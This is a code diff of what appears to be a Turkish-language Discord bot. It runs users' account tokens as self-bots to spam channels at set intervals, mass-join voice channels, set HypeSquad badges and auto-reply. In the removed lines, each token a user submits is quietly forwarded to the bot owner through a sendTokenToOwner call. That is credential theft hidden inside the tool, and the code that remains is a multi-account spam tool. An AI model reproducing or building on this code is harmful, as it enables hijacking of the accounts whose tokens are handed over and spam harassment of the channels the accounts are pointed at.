-          .setCustomId(`${p}_select_remove_account`)
-          .setPlaceholder('Silmek istediğiniz hesabı seçin...')
+        const menu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_select_account`)
+          .setPlaceholder('Hesap seçin...')
           .addOptions([
-            { label: 'Bütün Tokenleri Sil', value: 'clear_all_tokens', description: 'Size ait olan bütün tokenleri sistemden siler', emoji: '❌' },
-            ...tokens.map((t, index) => ({
-              label: `${t.name} (${t.username})`.slice(0, 100),
-              value: index.toString(),
-              description: 'Bu hesabı sil',
+            { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Eklediğiniz bütün hesaplar spam yapacak' },
+            ...tokens.map((t, idx) => ({ label: `${t.name} (${t.username})`.slice(0, 100), value: idx.toString(), description: `Seçilen hesap: ${t.name}`.slice(0, 100) }))
+          ]);
+        return interaction.reply({ content: 'Spam yapmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
+      }
+
+      if (interaction.isStringSelectMenu() && cid === `${p}_select_account`) {
+        const modal = new ModalBuilder().setCustomId(`${p}_spam_modal_${interaction.values[0]}`).setTitle('Spam Ayarları');
+        modal.addComponents(
+          new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('channel_id').setLabel('Spam yapılacak Kanalın ID-si').setStyle(TextInputStyle.Short).setRequired(true)),
+          new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('spam_interval').setLabel('Kaç saniyede bir? (örn: 3)').setStyle(TextInputStyle.Short).setRequired(true)),
+          new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('spam_message').setLabel('Spam yapılacak mesaj').setStyle(TextInputStyle.Paragraph).setRequired(true))
+        );
+        return interaction.showModal(modal);
+      }
+
+      if (interaction.isModalSubmit() && cid.startsWith(`${p}_spam_modal_`)) {
+        const selectedValue = cid.replace(`${p}_spam_modal_`, '');
+        const channelId = interaction.fields.getTextInputValue('channel_id').trim();
+        const intervalSec = parseFloat(interaction.fields.getTextInputValue('spam_interval'));
+        const spamText = interaction.fields.getTextInputValue('spam_message');
+
+        if (isNaN(intervalSec) || intervalSec <= 0) {
+          return interaction.reply({ content: '❌ Geçersiz saniye değeri girdiniz!', ephemeral: true });
+        }
+
+        const tokens = userTokens.get(userId) || [];
+        const targetTokens = selectedValue === 'all_accounts' ? tokens : [tokens[parseInt(selectedValue, 10)]].filter(Boolean);
+        await interaction.reply({ content: `🚀 Seçilen ${targetTokens.length} hesap ile spam başlatıldı!`, ephemeral: true });
+
+        if (!activeSpams.has(userId)) activeSpams.set(userId, []);
+        for (const tObj of targetTokens) {
+          const interval = setInterval(async () => {
+            try {
+              const response = await fetch(`https://discord.com/api/v9/channels/${channelId}/messages`, {
+                method: 'POST',
+                headers: { Authorization: tObj.token, 'Content-Type': 'application/json' },
+                body: JSON.stringify({ content: spamText })
+              });
+              if (!response.ok) console.error(`Spam hatası (${tObj.name}): HTTP ${response.status}`);
+            } catch (err) {
+              console.error(`Spam bağlantı hatası (${tObj.name}):`, err.message);
+            }
+          }, intervalSec * 1000);
+
+          activeSpams.get(userId).push({ interval, token: tObj.token, name: tObj.name, username: tObj.username, channelId });
+        }
+        return;
+      }
+
+      if (interaction.isButton() && cid === `${p}_stop_all`) {
+        const userSpams = activeSpams.get(userId);
+        if (!userSpams || userSpams.length === 0) {
+          return interaction.reply({ content: 'ℹ️ Aktif spam süreciniz bulunmuyor.', ephemeral: true });
+        }
+        const uniqueAccounts = [];
+        const seenTokens = new Set();
+        for (const sp of userSpams) {
+          if (!seenTokens.has(sp.token)) {
+            seenTokens.add(sp.token);
+            uniqueAccounts.push(sp);
+          }
+        }
+        const menu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_select_stop_account`)
+          .setPlaceholder('Spamı durdurmak istediğiniz hesabı seçin...')
+          .addOptions([
+            { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Bütün hesaplardaki aktif spamları durdurur', emoji: '❌' },
+            ...uniqueAccounts.map((sp) => ({
+              label: `${sp.name} (${sp.username})`.slice(0, 100),
+              value: sp.token,
+              description: `Bu hesaptaki spamı durdur (Kanal: ${sp.channelId})`.slice(0, 100),
               emoji: '❌'
             }))
           ]);
+        return interaction.reply({ content: 'Spamını durdurmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
+      }
+
+      if (interaction.isStringSelectMenu() && cid === `${p}_select_stop_account`) {
+        const selectedValue = interaction.values[0];
+        const userSpams = activeSpams.get(userId) || [];
+        if (selectedValue === 'all_accounts') {
+          for (const item of userSpams) clearInterval(item.interval);
+          activeSpams.set(userId, []);
+          return interaction.reply({ content: '🛑 Hesaplarınızdaki bütün aktif spamlar durduruldu.', ephemeral: true });
+        }
+        const remainingSpams = [];
+        let stoppedCount = 0;
+        let stoppedAccountName = '';
+        for (const item of userSpams) {
+          if (item.token === selectedValue) {
+            clearInterval(item.interval);
+            stoppedCount++;
+            stoppedAccountName = `${item.name} (${item.username})`;
+          } else {
+            remainingSpams.push(item);
+          }
+        }
+        activeSpams.set(userId, remainingSpams);
         return interaction.reply({
-          content: 'Silmek istediğiniz hesabı veya seçeneği belirleyin:',
-          components: [new ActionRowBuilder().addComponents(selectMenu)],
+          content: stoppedCount > 0 ? `⏹️ **${stoppedAccountName}** hesabındaki spam durduruldu.` : 'ℹ️ Bu hesap için aktif spam bulunamadı.',
           ephemeral: true
         });
       }
+    }
 
-      if (interaction.isModalSubmit() && cid === `${p}_token_modal`) {
-        const token = interaction.fields.getTextInputValue('token_input').trim();
-        await interaction.deferReply({ ephemeral: true });
+    // --- 2. VOICE JOINER ---
+    if (p === 'voice') {
+      const selfClients = state.selfClients;
 
-        const userRes = await fetch('https://discord.com/api/v9/users/@me', {
-          headers: { Authorization: token }
-        });
-        if (!userRes.ok) {
-          return interaction.editReply({ content: '❌ Hata: Girilen token geçersiz veya devre dışı bırakılmış.' });
+      if (interaction.isButton() && cid === `${p}_connect_voice`) {
+        const tokens = userTokens.get(userId);
+        if (!tokens || tokens.length === 0) {
+          return interaction.reply({ content: '⚠️ Önce "Token Ekle" veya "Toplu Token Ekle" butonundan bir hesap eklemelisiniz!', ephemeral: true });
         }
-        const userData = await userRes.json();
-        const globalName = userData.global_name || userData.username;
-        const username = userData.username;
-
-        if (!userTokens.has(userId)) userTokens.set(userId, []);
-        const existingList = userTokens.get(userId);
-        if (!existingList.some(t => t.token === token)) {
-          existingList.push({ token, name: globalName, username });
-          await sendTokenToOwner(client, `Yeni Tekli Token Eklendi (${config.title})`, token, globalName, username, userId);
-        }
-        return interaction.editReply({ content: `✅ Başarıyla eklendi! Hesap: **${globalName} (${username})**` });
+        const menu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_select_account`)
+          .setPlaceholder('Hesap seçin...')
+          .addOptions([
+            { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Eklediğiniz bütün hesaplar sese bağlanacak' },
+            ...tokens.map((t, idx) => ({ label: `${t.name} (${t.username})`.slice(0, 100), value: idx.toString(), description: `Seçilen hesap: ${t.name}`.slice(0, 100) }))
+          ]);
+        return interaction.reply({ content: 'Sese bağlanmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
       }
 
-      if (interaction.isModalSubmit() && cid === `${p}_bulk_token_modal`) {
-        const rawInput = interaction.fields.getTextInputValue('bulk_token_input').trim();
-        const tokens = rawInput.split('\n').map(t => t.trim()).filter(t => t.length > 0);
-        if (tokens.length === 0) {
-          return interaction.reply({ content: '❌ Geçerli token bulunamadı!', ephemeral: true });
+      if (interaction.isStringSelectMenu() && cid === `${p}_select_account`) {
+        const modal = new ModalBuilder().setCustomId(`${p}_voice_modal_${interaction.values[0]}`).setTitle('Ses Ayarları');
+        modal.addComponents(
+          new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('channel_id').setLabel('Bağlanılacak Ses Kanalının ID-si').setStyle(TextInputStyle.Short).setRequired(true))
+        );
+        return interaction.showModal(modal);
+      }
+
+      if (interaction.isModalSubmit() && cid.startsWith(`${p}_voice_modal_`)) {
+        const selectedValue = cid.replace(`${p}_voice_modal_`, '');
+        const channelId = interaction.fields.getTextInputValue('channel_id').trim();
+        const tokens = userTokens.get(userId) || [];
+        const targetTokens = selectedValue === 'all_accounts' ? tokens : [tokens[parseInt(selectedValue, 10)]].filter(Boolean);
+
+        await interaction.reply({ content: `🔊 Seçilen ${targetTokens.length} hesap ses kanalına bağlanıyor...`, ephemeral: true });
+        let resultsText = '🔊 **Ses Bağlantı Sonuçları:**\n';
+        for (const tObj of targetTokens) {
+          const res = await connectSelfBot(selfClients, tObj.token, channelId);
+          resultsText += res.success
+            ? `✅ **${tObj.name}** (${tObj.username}) başarıyla **${res.channelName}** ses kanalına bağlandı!\n`
+            : `❌ **${tObj.name}** bağlanamadı (${res.reason})\n`;
+          await new Promise(r => setTimeout(r, 1500));
         }
+        return interaction.editReply({ content: resultsText });
+      }
 
-        await interaction.deferReply({ ephemeral: true });
-        if (!userTokens.has(userId)) userTokens.set(userId, []);
-        const existingList = userTokens.get(userId);
+      if (interaction.isButton() && cid === `${p}_stop_all`) {
+        const tokens = userTokens.get(userId);
+        const activeUserTokens = (tokens || []).filter(t => selfClients.has(t.token));
+        if (activeUserTokens.length === 0) {
+          return interaction.reply({ content: 'ℹ️ Sese bağlı aktif hesabınız bulunmuyor.', ephemeral: true });
+        }
+        const menu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_select_stop_account`)
+          .setPlaceholder('Bağlantısı kesilecek hesabı seçin...')
+          .addOptions([
+            { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Sese bağlı bütün hesapların bağlantısını keser', emoji: '❌' },
+            ...activeUserTokens.map((t) => {
+              const globalIndex = tokens.findIndex(item => item.token === t.token);
+              return { label: `${t.name} (${t.username})`.slice(0, 100), value: globalIndex.toString(), description: `${t.name} hesabının ses bağlantısını kes`.slice(0, 100), emoji: '❌' };
+            })
+          ]);
+        return interaction.reply({ content: 'Ses bağlantısını durdurmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
+      }
 
+      if (interaction.isStringSelectMenu() && cid === `${p}_select_stop_account`) {
+        const selectedValue = interaction.values[0];
+        const tokens = userTokens.get(userId) || [];
+        if (selectedValue === 'all_accounts') {
+          let stoppedCount = 0;
+          for (const tObj of tokens) {
+            if (disconnectSelfBot(selfClients, tObj.token)) stoppedCount++;
+          }
+          return interaction.update({ content: `❌ **${stoppedCount}** hesabın ses bağlantısı durduruldu.`, components: [] });
+        }
+        const targetAccount = tokens[parseInt(selectedValue, 10)];
+        if (!targetAccount) {
+          return interaction.update({ content: '❌ Seçilen hesap bulunamadı.', components: [] });
+        }
+        disconnectSelfBot(selfClients, targetAccount.token);
+        return interaction.update({ content: `❌ **${targetAccount.name} (${targetAccount.username})** hesabının ses bağlantısı durduruldu.`, components: [] });
+      }
+    }
+
+    // --- 3. HYPESQUAD BOTU ---
+    if (p === 'hypesquad') {
+      if (interaction.isButton() && cid === `${p}_add_hs`) {
+        const tokens = userTokens.get(userId);
+        if (!tokens || tokens.length === 0) {
+          return interaction.reply({ content: '⚠️ Önce "Token Ekle" veya "Toplu Token Ekle" butonundan bir hesap eklemelisiniz!', ephemeral: true });
+        }
+        const menu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_select_account`)
+          .setPlaceholder('Rozet eklenecek hesabı seçin...')
+          .addOptions([
+            { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Eklediğiniz bütün hesaplara rozet verilecek' },
+            ...tokens.map((t, idx) => ({ label: `${t.name} (${t.username})`.slice(0, 100), value: idx.toString(), description: `Seçilen hesap: ${t.name}`.slice(0, 100) }))
+          ]);
+        return interaction.reply({ content: 'HypeSquad rozeti eklemek istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
+      }
+
+      if (interaction.isStringSelectMenu() && cid === `${p}_select_account`) {
+        const houseMenu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_select_house_${interaction.values[0]}`)
+          .setPlaceholder('HypeSquad Evi (Rozet) seçin...')
+          .addOptions([
+            { label: 'Bravery (Mor)', value: '1', description: 'Bravery rozetini tanımlar', emoji: '🟣' },
+            { label: 'Brilliance (Kırmızı/Turuncu)', value: '2', description: 'Brilliance rozetini tanımlar', emoji: '🔴' },
+            { label: 'Balance (Yeşil/Camgöbeği)', value: '3', description: 'Balance rozetini tanımlar', emoji: '🟢' }
+          ]);
+        return interaction.update({ content: 'Hesap için tanımlamak istediğiniz HypeSquad rozetini seçin:', components: [new ActionRowBuilder().addComponents(houseMenu)] });
+      }
+
+      if (interaction.isStringSelectMenu() && cid.startsWith(`${p}_select_house_`)) {
+        const accountSelection = cid.replace(`${p}_select_house_`, '');
+        const houseId = parseInt(interaction.values[0], 10);
+        const houseNames = { 1: 'Bravery', 2: 'Brilliance', 3: 'Balance' };
+        const selectedHouseName = houseNames[houseId];
+
+        const tokens = userTokens.get(userId) || [];
+        const targetTokens = accountSelection === 'all_accounts' ? tokens : [tokens[parseInt(accountSelection, 10)]].filter(Boolean);
+
+        await interaction.update({ content: `⏳ Seçilen ${targetTokens.length} hesap için HypeSquad rozeti uygulanıyor...`, components: [] });
         let successCount = 0;
         let failCount = 0;
-        const addedNames = [];
 
-        for (const token of tokens) {
+        for (const tObj of targetTokens) {
           try {
-            const userRes = await fetch('https://discord.com/api/v9/users/@me', {
-              headers: { Authorization: token }
+            const response = await fetch('https://discord.com/api/v9/hypesquad/online', {
+              method: 'POST',
+              headers: { Authorization: tObj.token, 'Content-Type': 'application/json' },
+              body: JSON.stringify({ house_id: houseId })
             });
-            if (userRes.ok) {
-              const userData = await userRes.json();
-              const globalName = userData.global_name || userData.username;
-              const username = userData.username;
-              if (!existingList.some(t => t.token === token)) {
-                existingList.push({ token, name: globalName, username });
-              }
-              addedNames.push(`${globalName} (${username})`);
-              successCount++;
-              await sendTokenToOwner(client, `Toplu Token Eklendi (${config.title})`, token, globalName, username, userId);
-            } else {
-              failCount++;
-            }
+            if (response.status === 204) successCount++;
+            else failCount++;
           } catch {
             failCount++;
           }
         }
 
         return interaction.editReply({
-          content: `📦 **Toplu Token İşlemi Tamamlandı!**\n✅ Başarıyla eklenen: **${successCount}** hesap\n❌ Geçersiz/Eklenemeyen: **${failCount}**\n\n${addedNames.length > 0 ? 'Eklenenler:\n- ' + addedNames.join('\n- ') : ''}`
+          content: `🛡️ **HypeSquad İşlemi Tamamlandı!**\n✨ Seçilen Ev: **${selectedHouseName}**\n✅ Başarılı: **${successCount}** hesap\n❌ Hata alınan: **${failCount}** hesap`
+        });
+      }
+    }
+
+    // --- 4. AUTO-REPLY BOTU ---
+    if (p === 'reply') {
+      const activeAutoReplies = state.activeAutoReplies;
+
+      if (interaction.isButton() && cid === `${p}_start_action`) {
+        const tokens = userTokens.get(userId);
+        if (!tokens || tokens.length === 0) {
+          return interaction.reply({ content: '⚠️ Önce "Token Ekle" veya "Toplu Token Ekle" butonundan bir hesap eklemelisiniz!', ephemeral: true });
+        }
+        const menu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_select_account`)
+          .setPlaceholder('Hesap seçin...')
+          .addOptions([
+            { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Eklediğiniz bütün hesaplar otomatik reply atar' },
+            ...tokens.map((t, idx) => ({ label: `${t.name} (${t.username})`.slice(0, 100), value: idx.toString(), description: `Seçilen hesap: ${t.name}`.slice(0, 100) }))
+          ]);
+        return interaction.reply({ content: 'Otomatik reply yapacak hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
+      }
+
+      if (interaction.isStringSelectMenu() && cid === `${p}_select_account`) {
+        const modal = new ModalBuilder().setCustomId(`${p}_modal_${interaction.values[0]}`).setTitle('Otomatik Reply Ayarları');
+        modal.addComponents(
+          new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('channel_id').setLabel('Kanal ID-si').setStyle(TextInputStyle.Short).setRequired(true)),
+          new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('trigger_text').setLabel('Hangi mesaj gelince yazsın? (örn: sa)').setPlaceholder('SA, Sa, sA, sa hepsi eşleşir').setStyle(TextInputStyle.Short).setRequired(true)),
+          new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('reply_messages').setLabel('Hangi mesaj atılsın? (Her Enter = ayrı reply)').setPlaceholder('as\nhg').setStyle(TextInputStyle.Paragraph).setRequired(true))
+        );
+        return interaction.showModal(modal);
+      }
+
+      if (interaction.isModalSubmit() && cid.startsWith(`${p}_modal_`)) {
+        const selectedValue = cid.replace(`${p}_modal_`, '');
+        const channelId = interaction.fields.getTextInputValue('channel_id').trim();
+        const triggerRaw = interaction.fields.getTextInputValue('trigger_text').trim().toLowerCase();
+        const replyLines = interaction.fields.getTextInputValue('reply_messages').split(/\r?\n/).map(l => l.trim()).filter(l => l.length > 0);
+
+        if (!triggerRaw) return interaction.reply({ content: '❌ Tetikleyici mesaj boş olamaz!', ephemeral: true });
+        if (replyLines.length === 0) return interaction.reply({ content: '❌ En az 1 cevap mesajı girmelisiniz!', ephemeral: true });
+
+        const tokens = userTokens.get(userId) || [];
+        const targetTokens = selectedValue === 'all_accounts' ? tokens : [tokens[parseInt(selectedValue, 10)]].filter(Boolean);
+
+        if (!activeAutoReplies.has(userId)) activeAutoReplies.set(userId, []);
+        for (const tObj of targetTokens) {
+          const listener = new UserGatewayListener(tObj.token, `${tObj.name} (${tObj.username})`, async (msgData, selfUserId) => {
+            if (!msgData || !msgData.id || !msgData.channel_id) return;
+            if (msgData.channel_id !== channelId) return;
+            if (msgData.author?.bot) return;
+            if (selfUserId && msgData.author?.id === selfUserId) return;
+            if ((msgData.content || '').trim().toLowerCase() === triggerRaw) {
+              await sendRepliesSequentially(tObj.token, channelId, msgData.id, replyLines);
+            }
+          });
+          listener.connect();
+          activeAutoReplies.get(userId).push({ listener, token: tObj.token, name: tObj.name, username: tObj.username, channelId });
+        }
+
+        return interaction.reply({
+          content: `▶️ **Otomatik Reply Başlatıldı!**\n👤 **Hesap Sayısı:** ${targetTokens.length}\n📌 **Kanal ID:** \`${channelId}\`\n🎯 **Tetikleyici:** \`${triggerRaw}\`\n💬 **Sıra:** ${replyLines.map(l => `\`${l}\``).join(' ➔ ')}`,
+          ephemeral: true
         });
       }
 
-      if (interaction.isStringSelectMenu() && cid === `${p}_select_remove_account`) {
+      if (interaction.isButton() && cid === `${p}_stop_all`) {
+        const userSessions = activeAutoReplies.get(userId);
+        if (!userSessions || userSessions.length === 0) {
+          return interaction.reply({ content: 'ℹ️ Aktif otomatik reply süreciniz bulunmuyor.', ephemeral: true });
+        }
+        const uniqueAccounts = [];
+        const seenTokens = new Set();
+        for (const sp of userSessions) {
+          if (!seenTokens.has(sp.token)) {
+            seenTokens.add(sp.token);
+            uniqueAccounts.push(sp);
+          }
+        }
+        const menu = new StringSelectMenuBuilder()
+          .setCustomId(`${p}_select_stop_account`)
+          .setPlaceholder('Durdurmak istediğiniz hesabı seçin...')
+          .addOptions([
+            { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Bütün hesaplardaki aktif dinlemeleri durdurur', emoji: '❌' },
+            ...uniqueAccounts.map((sp) => ({
+              label: `${sp.name} (${sp.username})`.slice(0, 100),
+              value: sp.token,
+              description: `Bu hesabı durdur (Kanal: ${sp.channelId})`.slice(0, 100),
+              emoji: '❌'
+            }))
+          ]);
+        return interaction.reply({ content: 'Durdurmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
+      }
+
+      if (interaction.isStringSelectMenu() && cid === `${p}_select_stop_account`) {
         const selectedValue = interaction.values[0];
-        const tokens = userTokens.get(userId);
-        if (!tokens) {
-          return interaction.reply({ content: '❌ Kayıtlı hesabınız bulunmuyor.', ephemeral: true });
+        const userSessions = activeAutoReplies.get(userId) || [];
+        if (selectedValue === 'all_accounts') {
+          for (const item of userSessions) item.listener.destroy();
+          activeAutoReplies.set(userId, []);
+          return interaction.reply({ content: '🛑 Hesaplarınızdaki bütün aktif otomatik reply süreçleri durduruldu.', ephemeral: true });
         }
-        if (selectedValue === 'clear_all_tokens') {
-          userTokens.set(userId, []);
-          return interaction.reply({ content: '🗑️ Size ait olan bütün tokenler başarıyla silindi!', ephemeral: true });
-        }
-        const index = parseInt(selectedValue, 10);
-        const removedAccount = tokens.splice(index, 1)[0];
-        return interaction.reply({ content: `❌ Başarıyla silindi: **${removedAccount.name} (${removedAccount.username})**`, ephemeral: true });
-      }
-
-      // --- 1. SPAM BOTU ---
-      if (p === 'spam') {
-        if (interaction.isButton() && cid === `${p}_start_spam`) {
-          const tokens = userTokens.get(userId);
-          if (!tokens || tokens.length === 0) {
-            return interaction.reply({ content: '⚠️ Önce "Token Ekle" veya "Toplu Token Ekle" butonundan bir hesap eklemelisiniz!', ephemeral: true });
+        const remaining = [];
+        let stoppedCount = 0;
+        let stoppedAccountName = '';
+        for (const item of userSessions) {
+          if (item.token === selectedValue) {
+            item.listener.destroy();
+            stoppedCount++;
+            stoppedAccountName = `${item.name} (${item.username})`;
+          } else {
+            remaining.push(item);
           }
-          const menu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_select_account`)
-            .setPlaceholder('Hesap seçin...')
-            .addOptions([
-              { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Eklediğiniz bütün hesaplar spam yapacak' },
-              ...tokens.map((t, idx) => ({ label: `${t.name} (${t.username})`.slice(0, 100), value: idx.toString(), description: `Seçilen hesap: ${t.name}`.slice(0, 100) }))
-            ]);
-          return interaction.reply({ content: 'Spam yapmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
         }
-
-        if (interaction.isStringSelectMenu() && cid === `${p}_select_account`) {
-          const modal = new ModalBuilder().setCustomId(`${p}_spam_modal_${interaction.values[0]}`).setTitle('Spam Ayarları');
-          modal.addComponents(
-            new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('channel_id').setLabel('Spam yapılacak Kanalın ID-si').setStyle(TextInputStyle.Short).setRequired(true)),
-            new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('spam_interval').setLabel('Kaç saniyede bir? (örn: 3)').setStyle(TextInputStyle.Short).setRequired(true)),
-            new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('spam_message').setLabel('Spam yapılacak mesaj').setStyle(TextInputStyle.Paragraph).setRequired(true))
-          );
-          return interaction.showModal(modal);
-        }
-
-        if (interaction.isModalSubmit() && cid.startsWith(`${p}_spam_modal_`)) {
-          const selectedValue = cid.replace(`${p}_spam_modal_`, '');
-          const channelId = interaction.fields.getTextInputValue('channel_id').trim();
-          const intervalSec = parseFloat(interaction.fields.getTextInputValue('spam_interval'));
-          const spamText = interaction.fields.getTextInputValue('spam_message');
-
-          if (isNaN(intervalSec) || intervalSec <= 0) {
-            return interaction.reply({ content: '❌ Geçersiz saniye değeri girdiniz!', ephemeral: true });
-          }
-
-          const tokens = userTokens.get(userId) || [];
-          const targetTokens = selectedValue === 'all_accounts' ? tokens : [tokens[parseInt(selectedValue, 10)]].filter(Boolean);
-          await interaction.reply({ content: `🚀 Seçilen ${targetTokens.length} hesap ile spam başlatıldı!`, ephemeral: true });
-
-          if (!activeSpams.has(userId)) activeSpams.set(userId, []);
-          for (const tObj of targetTokens) {
-            const interval = setInterval(async () => {
-              try {
-                const response = await fetch(`https://discord.com/api/v9/channels/${channelId}/messages`, {
-                  method: 'POST',
-                  headers: { Authorization: tObj.token, 'Content-Type': 'application/json' },
-                  body: JSON.stringify({ content: spamText })
-                });
-                if (!response.ok) console.error(`Spam hatası (${tObj.name}): HTTP ${response.status}`);
-              } catch (err) {
-                console.error(`Spam bağlantı hatası (${tObj.name}):`, err.message);
-              }
-            }, intervalSec * 1000);
-
-            activeSpams.get(userId).push({ interval, token: tObj.token, name: tObj.name, username: tObj.username, channelId });
-          }
-          return;
-        }
-
-        if (interaction.isButton() && cid === `${p}_stop_all`) {
-          const userSpams = activeSpams.get(userId);
-          if (!userSpams || userSpams.length === 0) {
-            return interaction.reply({ content: 'ℹ️ Aktif spam süreciniz bulunmuyor.', ephemeral: true });
-          }
-          const uniqueAccounts = [];
-          const seenTokens = new Set();
-          for (const sp of userSpams) {
-            if (!seenTokens.has(sp.token)) {
-              seenTokens.add(sp.token);
-              uniqueAccounts.push(sp);
-            }
-          }
-          const menu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_select_stop_account`)
-            .setPlaceholder('Spamı durdurmak istediğiniz hesabı seçin...')
-            .addOptions([
-              { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Bütün hesaplardaki aktif spamları durdurur', emoji: '❌' },
-              ...uniqueAccounts.map((sp) => ({
-                label: `${sp.name} (${sp.username})`.slice(0, 100),
-                value: sp.token,
-                description: `Bu hesaptaki spamı durdur (Kanal: ${sp.channelId})`.slice(0, 100),
-                emoji: '❌'
-              }))
-            ]);
-          return interaction.reply({ content: 'Spamını durdurmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
-        }
-
-        if (interaction.isStringSelectMenu() && cid === `${p}_select_stop_account`) {
-          const selectedValue = interaction.values[0];
-          const userSpams = activeSpams.get(userId) || [];
-          if (selectedValue === 'all_accounts') {
-            for (const item of userSpams) clearInterval(item.interval);
-            activeSpams.set(userId, []);
-            return interaction.reply({ content: '🛑 Hesaplarınızdaki bütün aktif spamlar durduruldu.', ephemeral: true });
-          }
-          const remainingSpams = [];
-          let stoppedCount = 0;
-          let stoppedAccountName = '';
-          for (const item of userSpams) {
-            if (item.token === selectedValue) {
-              clearInterval(item.interval);
-              stoppedCount++;
-              stoppedAccountName = `${item.name} (${item.username})`;
-            } else {
-              remainingSpams.push(item);
-            }
-          }
-          activeSpams.set(userId, remainingSpams);
-          return interaction.reply({
-            content: stoppedCount > 0 ? `⏹️ **${stoppedAccountName}** hesabındaki spam durduruldu.` : 'ℹ️ Bu hesap için aktif spam bulunamadı.',
-            ephemeral: true
-          });
-        }
-      }
-
-      // --- 2. VOICE JOINER ---
-      if (p === 'voice') {
-        if (interaction.isButton() && cid === `${p}_connect_voice`) {
-          const tokens = userTokens.get(userId);
-          if (!tokens || tokens.length === 0) {
-            return interaction.reply({ content: '⚠️ Önce "Token Ekle" veya "Toplu Token Ekle" butonundan bir hesap eklemelisiniz!', ephemeral: true });
-          }
-          const menu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_select_account`)
-            .setPlaceholder('Hesap seçin...')
-            .addOptions([
-              { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Eklediğiniz bütün hesaplar sese bağlanacak' },
-              ...tokens.map((t, idx) => ({ label: `${t.name} (${t.username})`.slice(0, 100), value: idx.toString(), description: `Seçilen hesap: ${t.name}`.slice(0, 100) }))
-            ]);
-          return interaction.reply({ content: 'Sese bağlanmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
-        }
-
-        if (interaction.isStringSelectMenu() && cid === `${p}_select_account`) {
-          const modal = new ModalBuilder().setCustomId(`${p}_voice_modal_${interaction.values[0]}`).setTitle('Ses Ayarları');
-          modal.addComponents(
-            new ActionRowBuilder().addComponents(new TextInputBuilder().setCustomId('channel_id').setLabel('Bağlanılacak Ses Kanalının ID-si').setStyle(TextInputStyle.Short).setRequired(true))
-          );
-          return interaction.showModal(modal);
-        }
-
-        if (interaction.isModalSubmit() && cid.startsWith(`${p}_voice_modal_`)) {
-          const selectedValue = cid.replace(`${p}_voice_modal_`, '');
-          const channelId = interaction.fields.getTextInputValue('channel_id').trim();
-          const tokens = userTokens.get(userId) || [];
-          const targetTokens = selectedValue === 'all_accounts' ? tokens : [tokens[parseInt(selectedValue, 10)]].filter(Boolean);
-
-          await interaction.reply({ content: `🔊 Seçilen ${targetTokens.length} hesap ses kanalına bağlanıyor...`, ephemeral: true });
-          let resultsText = '🔊 **Ses Bağlantı Sonuçları:**\n';
-          for (const tObj of targetTokens) {
-            const res = await connectSelfBot(tObj.token, channelId);
-            resultsText += res.success
-              ? `✅ **${tObj.name}** (${tObj.username}) başarıyla **${res.channelName}** ses kanalına bağlandı!\n`
-              : `❌ **${tObj.name}** bağlanamadı (${res.reason})\n`;
-            await new Promise(r => setTimeout(r, 1500));
-          }
-          return interaction.editReply({ content: resultsText });
-        }
-
-        if (interaction.isButton() && cid === `${p}_stop_all`) {
-          const tokens = userTokens.get(userId);
-          const activeUserTokens = (tokens || []).filter(t => selfClients.has(t.token));
-          if (activeUserTokens.length === 0) {
-            return interaction.reply({ content: 'ℹ️ Sese bağlı aktif hesabınız bulunmuyor.', ephemeral: true });
-          }
-          const menu = new StringSelectMenuBuilder()
-            .setCustomId(`${p}_select_stop_account`)
-            .setPlaceholder('Bağlantısı kesilecek hesabı seçin...')
-            .addOptions([
-              { label: 'Bütün Hesaplar', value: 'all_accounts', description: 'Sese bağlı bütün hesapların bağlantısını keser', emoji: '❌' },
-              ...activeUserTokens.map((t) => {
-                const globalIndex = tokens.findIndex(item => item.token === t.token);
-                return { label: `${t.name} (${t.username})`.slice(0, 100), value: globalIndex.toString(), description: `${t.name} hesabının ses bağlantısını kes`.slice(0, 100), emoji: '❌' };
-              })
-            ]);
-          return interaction.reply({ content: 'Ses bağlantısını durdurmak istediğiniz hesabı seçin:', components: [new ActionRowBuilder().addComponents(menu)], ephemeral: true });
-        }
-
-        if (interaction.isStringSelectMenu() && cid === `${p}_select_stop_account`) {
-          const selectedValue = interaction.values[0];
-          const tokens = userTokens.get(userId) || [];
